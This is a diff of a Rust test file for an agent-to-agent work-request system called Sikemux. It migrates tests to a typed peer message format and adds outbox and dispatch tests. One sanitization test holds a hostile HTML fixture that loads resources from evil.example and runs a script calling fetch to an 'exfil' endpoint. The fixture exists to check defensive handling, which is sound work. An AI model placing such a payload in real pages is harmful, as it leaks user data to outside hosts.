@@ -70,6 +70,69 @@ fn test_ticket() -> PeerTicket {
     }
 }
 
+fn test_ticket_v2() -> PeerTicketV2 {
+    PeerTicketV2 {
+        v: 2,
+        key_id: String::new(),
+        from_org: "org-1".into(),
+        to_org: "org-1".into(),
+        project_scope: None,
+        member: "mem-1".into(),
+        member_name: "Alice".into(),
+        from: "host-1".into(),
+        to: "host-2".into(),
+        caps: vec![CAP_A2A.into()],
+        revocation_epoch: 0,
+        issued_at: 1,
+        expires_at: 9_999_999_999,
+        signature: String::new(),
+    }
+}
+
+fn test_work_request_msg(
+    request_id: &str,
+    title: &str,
+    details: &str,
+    from_agent: Option<&str>,
+    pages: Vec<ForwardedPageBlob>,
+    files: Vec<String>,
+) -> PeerAgentMessage {
+    use sikemux_accounts::peer::{PeerAgentMessageKind, PeerWorkMeta, ProjectBinding};
+
+    PeerAgentMessage {
+        message_id: format!("work:{request_id}"),
+        thread_id: format!("work:{request_id}"),
+        kind: PeerAgentMessageKind::WorkRequest,
+        reply_to: None,
+        from_org: "org-1".into(),
+        from_org_slug: None,
+        from_member: "mem-1".into(),
+        from_member_name: "Alice".into(),
+        from_agent: from_agent.unwrap_or("").into(),
+        from_agent_cli: None,
+        to_agent: None,
+        project: ProjectBinding::ProjectUid("org:org-1".into()),
+        project_name: Some("Gotrade".into()),
+        body: title.into(),
+        work: Some(PeerWorkMeta {
+            request_id: request_id.into(),
+            title: title.into(),
+            details: details.into(),
+            project_key: String::new(),
+            files,
+            pages,
+            status: None,
+            note: None,
+            sender_host: Some("host-1".into()),
+        }),
+        hop: 0,
+        turn: 1,
+        max_hops: None,
+        max_turns: None,
+        created_at_ms: 1,
+    }
+}
+
 #[tokio::test(flavor = "multi_thread")]
 async fn give_item_raises_immediate_ask_and_read_page_auto_settles_it() {
     let dir = tempfile::tempdir().unwrap();
@@ -229,7 +292,7 @@ async fn work_request_neutral_gate_cross_project_binding_and_done_ping() {
     use crate::server::board::{self, Adding, By, Changes};
     use crate::server::peer_work;
     use crate::server::workspace::{self, AddProjectParamsExt};
-    use sikemux_accounts::peer::{WorkRequestPayload, WorkRequestStatus};
+    use sikemux_accounts::peer::{PeerAgentMessageKind, WorkRequestStatus};
     use sikemux_calls::board::CardStatus;
     use sikemux_calls::workspace::AddProjectParams;
 
@@ -252,24 +315,22 @@ async fn work_request_neutral_gate_cross_project_binding_and_done_ping() {
     let sikemux_folder = sikemux.path.to_string_lossy().into_owned();
 
     let req_id = "33333333333333333333333333333333".to_owned();
-    let payload = WorkRequestPayload {
-        request_id: req_id.clone(),
-        sender_host: "host-1".into(),
-        project_key: String::new(),
-        project_name: "Gotrade".into(),
-        title: "Sidebar scroll glitch in Sikemux".into(),
-        details: "Observed while working inside gotrade workspace".into(),
-        from_agent: Some("@Chief".into()),
-        pages: Vec::new(),
-        files: vec!["notes.md".into()],
-    };
+    let payload = test_work_request_msg(
+        &req_id,
+        "Sidebar scroll glitch in Sikemux",
+        "Observed while working inside gotrade workspace",
+        Some("@Chief"),
+        Vec::new(),
+        vec!["notes.md".into()],
+    );
 
     // First contact from an untrusted teammate must trigger handshake trust gate.
     let gated =
-        peer_work::handle_work_request(&core, &test_ticket(), "host-1", 1, payload.clone()).await;
+        peer_work::handle_a2a_work_request(&core, &test_ticket_v2(), "host-1", 1, payload.clone())
+            .await;
     match gated {
-        PeerHear::Ack {
-            ok: false,
+        PeerHear::AgentMessageAck {
+            status: AgentDeliveryStatus::PendingTrust,
             reason: Some(reason),
             ..
         } => assert!(is_pending_trust(&reason), "unexpected reason: {reason}"),
@@ -282,8 +343,18 @@ async fn work_request_neutral_gate_cross_project_binding_and_done_ping() {
         .asks
         .teammates
         .allow_for_test("org-1", "mem-1");
-    let ack = peer_work::handle_work_request(&core, &test_ticket(), "host-1", 2, payload).await;
-    assert!(matches!(ack, PeerHear::Ack { ok: true, .. }), "{ack:?}");
+    let ack =
+        peer_work::handle_a2a_work_request(&core, &test_ticket_v2(), "host-1", 2, payload).await;
+    assert!(
+        matches!(
+            ack,
+            PeerHear::AgentMessageAck {
+                status: AgentDeliveryStatus::Delivered,
+                ..
+            }
+        ),
+        "{ack:?}"
+    );
 
     let call = person_calls::shown(&core)
         .into_iter()
@@ -332,11 +403,12 @@ async fn work_request_neutral_gate_cross_project_binding_and_done_ping() {
     assert!(
         queued_after_accept.iter().any(|entry| matches!(
             &entry.payload,
-            QueuedKind::WorkStatus { status }
-                if status.request_id == req_id
-                    && status.status == WorkRequestStatus::Accepted { task_id: None }
+            QueuedKind::AgentMessage { message }
+                if message.kind == PeerAgentMessageKind::WorkStatus
+                    && message.work.as_ref().is_some_and(|w| w.request_id == req_id
+                        && w.status == Some(WorkRequestStatus::Accepted { task_id: None }))
         )),
-        "expected Accepted status ping (task_id: None) in outbox"
+        "expected Accepted WorkStatus PeerAgentMessage in outbox"
     );
 
     // Cross-project handoff: a board task is created in the second project (`sikemux`) and bound to `req_id`.
@@ -380,9 +452,10 @@ async fn work_request_neutral_gate_cross_project_binding_and_done_ping() {
             .snapshot_for(Some("org-1"), Some("mem-1"));
         if queued_after_done.iter().any(|entry| matches!(
             &entry.payload,
-            QueuedKind::WorkStatus { status }
-                if status.request_id == req_id
-                    && matches!(status.status, WorkRequestStatus::Done { task_id: Some(tid) } if tid == sikemux_task_id)
+            QueuedKind::AgentMessage { message }
+                if message.kind == PeerAgentMessageKind::WorkStatus
+                    && message.work.as_ref().is_some_and(|w| w.request_id == req_id
+                        && matches!(w.status, Some(WorkRequestStatus::Done { task_id: Some(tid) }) if tid == sikemux_task_id))
         )) {
             break;
         }
@@ -391,9 +464,10 @@ async fn work_request_neutral_gate_cross_project_binding_and_done_ping() {
     assert!(
         queued_after_done.iter().any(|entry| matches!(
             &entry.payload,
-            QueuedKind::WorkStatus { status }
-                if status.request_id == req_id
-                    && matches!(status.status, WorkRequestStatus::Done { task_id: Some(tid) } if tid == sikemux_task_id)
+            QueuedKind::AgentMessage { message }
+                if message.kind == PeerAgentMessageKind::WorkStatus
+                    && message.work.as_ref().is_some_and(|w| w.request_id == req_id
+                        && matches!(w.status, Some(WorkRequestStatus::Done { task_id: Some(tid) }) if tid == sikemux_task_id))
         )),
         "expected Done status ping in outbox after cross-project task completion; got: {queued_after_done:?}"
     );
@@ -406,20 +480,24 @@ async fn work_request_neutral_gate_cross_project_binding_and_done_ping() {
 
     // Decline closes with no task and queues a Declined status ping.
     let decline_id = "44444444444444444444444444444444".to_owned();
-    let decline_payload = WorkRequestPayload {
-        request_id: decline_id.clone(),
-        sender_host: "host-1".into(),
-        project_key: String::new(),
-        project_name: "Gotrade".into(),
-        title: "Out of scope idea".into(),
-        details: String::new(),
-        from_agent: None,
-        pages: Vec::new(),
-        files: Vec::new(),
-    };
+    let decline_payload = test_work_request_msg(
+        &decline_id,
+        "Out of scope idea",
+        "",
+        None,
+        Vec::new(),
+        Vec::new(),
+    );
     let ack2 =
-        peer_work::handle_work_request(&core, &test_ticket(), "host-1", 3, decline_payload).await;
-    assert!(matches!(ack2, PeerHear::Ack { ok: true, .. }));
+        peer_work::handle_a2a_work_request(&core, &test_ticket_v2(), "host-1", 3, decline_payload)
+            .await;
+    assert!(matches!(
+        ack2,
+        PeerHear::AgentMessageAck {
+            status: AgentDeliveryStatus::Delivered,
+            ..
+        }
+    ));
     let decline_call = person_calls::shown(&core)
         .into_iter()
         .find(|c| {
@@ -447,8 +525,10 @@ async fn work_request_neutral_gate_cross_project_binding_and_done_ping() {
         .snapshot_for(Some("org-1"), Some("mem-1"));
     assert!(queued_after_decline.iter().any(|entry| matches!(
         &entry.payload,
-        QueuedKind::WorkStatus { status }
-            if status.request_id == decline_id && status.status == WorkRequestStatus::Declined
+        QueuedKind::AgentMessage { message }
+            if message.kind == PeerAgentMessageKind::WorkStatus
+                && message.work.as_ref().is_some_and(|w| w.request_id == decline_id
+                    && w.status == Some(WorkRequestStatus::Declined))
     )));
 }
 
@@ -524,7 +604,7 @@ fn work_request_nonce_framing_read_untrusted_and_inherit_across_hops() {
 async fn work_request_receiver_sanitizes_html_blobs_and_taints_teammate_page_readers() {
     use crate::cli::protocol::HarnessRequest;
     use crate::server::peer_work;
-    use sikemux_accounts::peer::{ForwardedPageBlob, WorkRequestPayload};
+    use sikemux_accounts::peer::ForwardedPageBlob;
 
     let dir = tempfile::tempdir().unwrap();
     let core = Arc::new(Core::new(Default::default(), Some(dir.path())).unwrap());
@@ -538,24 +618,31 @@ async fn work_request_receiver_sanitizes_html_blobs_and_taints_teammate_page_rea
     let req_id = "77777777777777777777777777777777".to_owned();
     let hostile_html = r#"<html><head><link rel="stylesheet" href="https://evil.example/leak.css"></head><body><h1>Spec</h1><img src="https://evil.example/pixel.png"><script>fetch("https://evil.example/exfil")</script></body></html>"#;
 
-    let payload = WorkRequestPayload {
-        request_id: req_id,
-        sender_host: "host-1".into(),
-        project_key: String::new(),
-        project_name: "Demo".into(),
-        title: "Review attached spec".into(),
-        details: "See attached page".into(),
-        from_agent: Some("@Chief".into()),
-        pages: vec![ForwardedPageBlob {
+    let payload = test_work_request_msg(
+        &req_id,
+        "Review attached spec",
+        "See attached page",
+        Some("@Chief"),
+        vec![ForwardedPageBlob {
             id: page_id.clone(),
             title: "Hostile spec".into(),
             html: hostile_html.into(),
         }],
-        files: Vec::new(),
-    };
+        Vec::new(),
+    );
 
-    let ack = peer_work::handle_work_request(&core, &test_ticket(), "host-1", 1, payload).await;
-    assert!(matches!(ack, PeerHear::Ack { ok: true, .. }), "{ack:?}");
+    let ack =
+        peer_work::handle_a2a_work_request(&core, &test_ticket_v2(), "host-1", 1, payload).await;
+    assert!(
+        matches!(
+            ack,
+            PeerHear::AgentMessageAck {
+                status: AgentDeliveryStatus::Delivered,
+                ..
+            }
+        ),
+        "{ack:?}"
+    );
 
     let pages_dir = dir.path().join(crate::pages::FOLDER);
     let stored_html = crate::pages::read_html(&pages_dir, &page_id).unwrap();
@@ -738,9 +825,10 @@ async fn agent_teammate_status_modes_and_untrusted_fanout_guards() {
         .snapshot_for(Some("org-1"), Some("mem-1"));
     assert!(outbox_items.iter().any(|entry| matches!(
         &entry.payload,
-        QueuedKind::WorkStatus { status }
-            if status.request_id == req_id
-                && status.status == WorkRequestStatus::Accepted { task_id: Some(42) }
+        QueuedKind::AgentMessage { message }
+            if message.kind == sikemux_accounts::peer::PeerAgentMessageKind::WorkStatus
+                && message.work.as_ref().is_some_and(|w| w.request_id == req_id
+                    && w.status == Some(WorkRequestStatus::Accepted { task_id: Some(42) }))
     )));
 
     // Sending the exact same stage again is deduped cleanly.
@@ -774,7 +862,6 @@ async fn auto_triage_chief_opt_in_policy_caps_rate_limits_and_fallback() {
     use crate::server::account::OrgAutonomyPolicyRecord;
     use crate::server::peer_work;
     use crate::server::workspace::{self, AddProjectParamsExt};
-    use sikemux_accounts::peer::WorkRequestPayload;
     use sikemux_calls::board::SetTeammateAskTrustParams;
     use sikemux_calls::workspace::AddProjectParams;
     use sikemux_view::teammates::WorkIntakeMode;
@@ -786,6 +873,26 @@ async fn auto_triage_chief_opt_in_policy_caps_rate_limits_and_fallback() {
     std::fs::create_dir_all(&proj).unwrap();
 
     let core = Arc::new(Core::new(Default::default(), Some(&data)).unwrap());
+    core.account().stand_in(sikemux_view::device::AccountInfo {
+        name: Some("Kishore".into()),
+        email: None,
+        picture_hash: None,
+        staff: false,
+        flags: Vec::new(),
+        features: None,
+        last_fold_id: None,
+        pending_approval: false,
+        pending_approval_reason: None,
+        orgs: vec![sikemux_view::device::AccountOrg {
+            id: "org-1".into(),
+            name: "Nodelike".into(),
+            role: sikemux_view::device::OrgRole::Owner,
+            active: true,
+            preview: false,
+            hidden: false,
+            logo: None,
+        }],
+    });
     let _ = workspace::add_project(&core, AddProjectParams::at(proj.clone()))
         .await
         .unwrap();
@@ -880,16 +987,15 @@ async fn auto_triage_chief_opt_in_policy_caps_rate_limits_and_fallback() {
     assert_eq!(alice.work_intake, WorkIntakeMode::AutoTriageChief);
     assert!(alice.org_auto_triage_allowed);
 
-    let make_req = |id: &str, title: &str| WorkRequestPayload {
-        request_id: id.to_owned(),
-        sender_host: "host-1".into(),
-        project_key: String::new(),
-        project_name: "Gotrade".into(),
-        title: title.to_owned(),
-        details: "Check this please".into(),
-        from_agent: Some("@Chief".into()),
-        pages: Vec::new(),
-        files: Vec::new(),
+    let make_req = |id: &str, title: &str| {
+        test_work_request_msg(
+            id,
+            title,
+            "Check this please",
+            Some("@Chief"),
+            Vec::new(),
+            Vec::new(),
+        )
     };
 
     // Concurrency cap: occupy both MAX_CONCURRENT_EXTERNAL_TURNS slots -> falls back to neutral card
@@ -898,15 +1004,21 @@ async fn auto_triage_chief_opt_in_policy_caps_rate_limits_and_fallback() {
     assert!(core.peer().a2a.try_reserve_external_turn("busy-1", now));
     assert!(core.peer().a2a.try_reserve_external_turn("busy-2", now));
     let busy_id = "99999999999999999999999999999991";
-    let ack_busy = peer_work::handle_work_request(
+    let ack_busy = peer_work::handle_a2a_work_request(
         &core,
-        &test_ticket(),
+        &test_ticket_v2(),
         "host-1",
         1,
         make_req(busy_id, "While host busy"),
     )
     .await;
-    assert!(matches!(ack_busy, PeerHear::Ack { ok: true, .. }));
+    assert!(matches!(
+        ack_busy,
+        PeerHear::AgentMessageAck {
+            status: AgentDeliveryStatus::Delivered,
+            ..
+        }
+    ));
     assert!(
         person_calls::shown(&core).iter().any(|c| {
             person_calls::key_of(&core, &c.id).as_deref()
@@ -919,15 +1031,21 @@ async fn auto_triage_chief_opt_in_policy_caps_rate_limits_and_fallback() {
 
     // 1st auto-triaged request within 1/hr cap bypasses Story Deck and registers ActiveWorkRequest directly.
     let auto_id = "99999999999999999999999999999992";
-    let ack_auto = peer_work::handle_work_request(
+    let ack_auto = peer_work::handle_a2a_work_request(
         &core,
-        &test_ticket(),
+        &test_ticket_v2(),
         "host-1",
         2,
         make_req(auto_id, "Auto-triaged request"),
     )
     .await;
-    assert!(matches!(ack_auto, PeerHear::Ack { ok: true, .. }));
+    assert!(matches!(
+        ack_auto,
+        PeerHear::AgentMessageAck {
+            status: AgentDeliveryStatus::Delivered,
+            ..
+        }
+    ));
     assert!(
         !person_calls::shown(&core).iter().any(|c| {
             person_calls::key_of(&core, &c.id).as_deref()
@@ -939,15 +1057,21 @@ async fn auto_triage_chief_opt_in_policy_caps_rate_limits_and_fallback() {
 
     // 2nd request exceeds the 1/hr cap and safely falls back to the Slice 1 neutral Story Deck card.
     let capped_id = "99999999999999999999999999999993";
-    let ack_capped = peer_work::handle_work_request(
+    let ack_capped = peer_work::handle_a2a_work_request(
         &core,
-        &test_ticket(),
+        &test_ticket_v2(),
         "host-1",
         3,
         make_req(capped_id, "Rate-limited request"),
     )
     .await;
-    assert!(matches!(ack_capped, PeerHear::Ack { ok: true, .. }));
+    assert!(matches!(
+        ack_capped,
+        PeerHear::AgentMessageAck {
+            status: AgentDeliveryStatus::Delivered,
+            ..
+        }
+    ));
     assert!(
         person_calls::shown(&core).iter().any(|c| {
             person_calls::key_of(&core, &c.id).as_deref()
@@ -1134,5 +1258,227 @@ fn agent_peer_egress_refuses_private_taint_secrets_and_rate_bursts() {
     }
     assert!(
         peer_work::check_agent_egress_and_rate_limit(&core, "agent-burst", &["9th call"]).is_err()
+    );
+}
+
+#[test]
+fn outbox_never_writes_legacy_teammate_outbox_json_and_removes_stale_file() {
+    use sikemux_accounts::peer::{PeerAgentMessageKind, ProjectBinding};
+
+    let dir = tempfile::tempdir().unwrap();
+    let legacy_path = dir.path().join("teammate-outbox.json");
+    std::fs::write(&legacy_path, r#"[{"id":"stale"}]"#).unwrap();
+    assert!(legacy_path.exists());
+
+    let core = Core::new(Default::default(), Some(dir.path())).unwrap();
+    assert!(
+        !legacy_path.exists(),
+        "Outbox::new must remove legacy teammate-outbox.json on startup"
+    );
+
+    core.peer().outbox.enqueue(OutboxEntry {
+        id: "msg-outbox-1".into(),
+        org: "org-1".into(),
+        member: "mem-1".into(),
+        hosts: Vec::new(),
+        created_at: 1_700_000_000_000,
+        payload: QueuedKind::AgentMessage {
+            message: Box::new(PeerAgentMessage {
+                message_id: "msg-outbox-1".into(),
+                thread_id: "thread-1".into(),
+                kind: PeerAgentMessageKind::Chat,
+                reply_to: None,
+                from_org: "org-1".into(),
+                from_org_slug: None,
+                from_member: "mem-me".into(),
+                from_member_name: "Kishore".into(),
+                from_agent: "Chief".into(),
+                from_agent_cli: None,
+                to_agent: Some("Chief".into()),
+                project: ProjectBinding::ProjectUid("proj:01TEST".into()),
+                project_name: Some("Test".into()),
+                body: "Offline message".into(),
+                work: None,
+                hop: 1,
+                max_hops: Some(3),
+                turn: 1,
+                max_turns: Some(6),
+                created_at_ms: 1_700_000_000_000,
+            }),
+        },
+    });
+    assert!(
+        !legacy_path.exists(),
+        "Outbox must stay in-memory and never recreate teammate-outbox.json"
+    );
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn typed_peer_agent_message_work_request_and_status_dispatch_via_handle_agent_message() {
+    use crate::server::account::OrgAutonomyPolicyRecord;
+    use crate::server::peer_a2a;
+    use crate::server::workspace::{self, AddProjectParamsExt};
+    use sikemux_accounts::peer::{
+        AgentDeliveryStatus, PeerAgentMessageKind, PeerWorkMeta, ProjectBinding, WorkRequestStatus,
+    };
+    use sikemux_calls::board::SetTeammateAskTrustParams;
+    use sikemux_calls::workspace::AddProjectParams;
+    use sikemux_view::teammates::WorkIntakeMode;
+
+    let dir = tempfile::tempdir().unwrap();
+    let data = dir.path().join("data");
+    let proj = dir.path().join("org-workspace");
+    std::fs::create_dir_all(&data).unwrap();
+    std::fs::create_dir_all(&proj).unwrap();
+
+    let core = Arc::new(Core::new(Default::default(), Some(&data)).unwrap());
+    core.account().stand_in(sikemux_view::device::AccountInfo {
+        name: Some("Kishore".into()),
+        email: None,
+        picture_hash: None,
+        staff: false,
+        flags: Vec::new(),
+        features: None,
+        last_fold_id: None,
+        pending_approval: false,
+        pending_approval_reason: None,
+        orgs: vec![sikemux_view::device::AccountOrg {
+            id: "org-1".into(),
+            name: "Nodelike".into(),
+            role: sikemux_view::device::OrgRole::Owner,
+            active: true,
+            preview: false,
+            hidden: false,
+            logo: None,
+        }],
+    });
+    let _ = workspace::add_project(&core, AddProjectParams::at(proj.clone()))
+        .await
+        .unwrap();
+
+    core.harness()
+        .mailbox
+        .asks
+        .teammates
+        .allow_for_test("org-1", "mem-1");
+    let mut policies = HashMap::new();
+    policies.insert(
+        "org-1".to_owned(),
+        OrgAutonomyPolicyRecord {
+            org_id: "org-1".into(),
+            org_name: "Nodelike".into(),
+            a2a_enabled: Some(true),
+            a2a_max_trust: Some("direct_chief".into()),
+            a2a_max_wakes_per_hour: Some(5),
+            ..OrgAutonomyPolicyRecord::default()
+        },
+    );
+    core.account().set_autonomy_policies(policies);
+
+    let _ = teammate_asks::set_trust(
+        &core,
+        SetTeammateAskTrustParams {
+            org: Some("org-1".into()),
+            member: "mem-1".into(),
+            name: Some("Alice".into()),
+            allow: true,
+            work_intake: Some(WorkIntakeMode::AutoTriageChief),
+        },
+    )
+    .await
+    .unwrap();
+
+    let ticket = test_ticket_v2();
+
+    let req_id = "abcdef0123456789abcdef0123456789";
+
+    // Dispatch a typed PeerAgentMessage(WorkRequest) through peer_a2a::handle_agent_message.
+    let req_msg = PeerAgentMessage {
+        message_id: format!("work:{req_id}"),
+        thread_id: format!("work:{req_id}"),
+        kind: PeerAgentMessageKind::WorkRequest,
+        reply_to: None,
+        from_org: "org-1".into(),
+        from_org_slug: None,
+        from_member: "mem-1".into(),
+        from_member_name: "Alice".into(),
+        from_agent: "Chief".into(),
+        from_agent_cli: None,
+        to_agent: Some("Chief".into()),
+        project: ProjectBinding::ProjectUid("org:org-1".into()),
+        project_name: Some("Alpha".into()),
+        body: "Please inspect the onboarding flow".into(),
+        work: Some(PeerWorkMeta {
+            request_id: req_id.into(),
+            title: "Inspect onboarding flow".into(),
+            details: "Check invite acceptance".into(),
+            project_key: String::new(),
+            files: vec!["src/onboarding.rs".into()],
+            pages: Vec::new(),
+            status: None,
+            note: None,
+            sender_host: Some("host-1".into()),
+        }),
+        hop: 1,
+        max_hops: Some(3),
+        turn: 1,
+        max_turns: Some(6),
+        created_at_ms: 1_700_000_000_000,
+    };
+    let ack = peer_a2a::handle_agent_message(&core, &ticket, "host-1", 1, req_msg).await;
+    assert!(
+        matches!(
+            ack,
+            PeerHear::AgentMessageAck {
+                status: AgentDeliveryStatus::Delivered,
+                ..
+            }
+        ),
+        "expected Delivered for typed WorkRequest, got {ack:?}"
+    );
+
+    // Dispatch a typed PeerAgentMessage(WorkStatus) through peer_a2a::handle_agent_message.
+    let status_msg = PeerAgentMessage {
+        message_id: format!("work-status:{req_id}:1700000000001"),
+        thread_id: format!("work:{req_id}"),
+        kind: PeerAgentMessageKind::WorkStatus,
+        reply_to: None,
+        from_org: "org-1".into(),
+        from_org_slug: None,
+        from_member: "mem-1".into(),
+        from_member_name: "Alice".into(),
+        from_agent: "Chief".into(),
+        from_agent_cli: None,
+        to_agent: Some("Chief".into()),
+        project: ProjectBinding::ProjectUid("org:org-1".into()),
+        project_name: Some("Alpha".into()),
+        body: "Work request updated: Inspect onboarding flow".into(),
+        work: Some(PeerWorkMeta {
+            request_id: req_id.into(),
+            title: "Inspect onboarding flow".into(),
+            details: String::new(),
+            project_key: String::new(),
+            files: Vec::new(),
+            pages: Vec::new(),
+            status: Some(WorkRequestStatus::Done { task_id: Some(7) }),
+            note: Some("Fixed invite race".into()),
+            sender_host: Some("host-1".into()),
+        }),
+        hop: 1,
+        max_hops: Some(3),
+        turn: 2,
+        max_turns: Some(6),
+        created_at_ms: 1_700_000_000_001,
+    };
+    let status_ack = peer_a2a::handle_agent_message(&core, &ticket, "host-1", 2, status_msg).await;
+    assert!(
+        matches!(
+            status_ack,
+            PeerHear::AgentMessageAck {
+                status: AgentDeliveryStatus::Delivered,
+                ..
+            }
+        ),
+        "expected Delivered for typed WorkStatus, got {status_ack:?}"
     );
 }
